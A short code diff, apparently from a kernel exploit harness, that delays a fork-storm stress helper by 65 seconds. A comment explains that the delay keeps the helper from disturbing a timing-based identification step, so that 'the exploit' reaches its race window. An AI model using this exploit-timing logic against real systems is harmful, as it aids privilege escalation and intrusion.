@@ -433,6 +433,14 @@ static pid_t q_stress_start(void)
     pid_t pid = fork();
     if (pid == 0) {
         q_write_str("/proc/self/oom_score_adj", "-500");
+        /* Let the timing-based Ksnitch identification (two rounds, ~60s on
+         * TCG) finish before the fork/exit storm starts.  A fork storm running
+         * during Ksnitch corrupts its timing confirmations (observed 104 vs
+         * ~18 constraints) and makes the O(252-base) search time out before
+         * the exploit ever reaches the R6 fixed window.  The stress helper is
+         * meant to exercise the fixed release/drain/confirmation window, which
+         * starts at ~62-70s on the normal run, so start it at 65s. */
+        sleep(65);
         unsigned long seed = (unsigned long)getpid();
         for (;;) {
             pid_t c = fork();
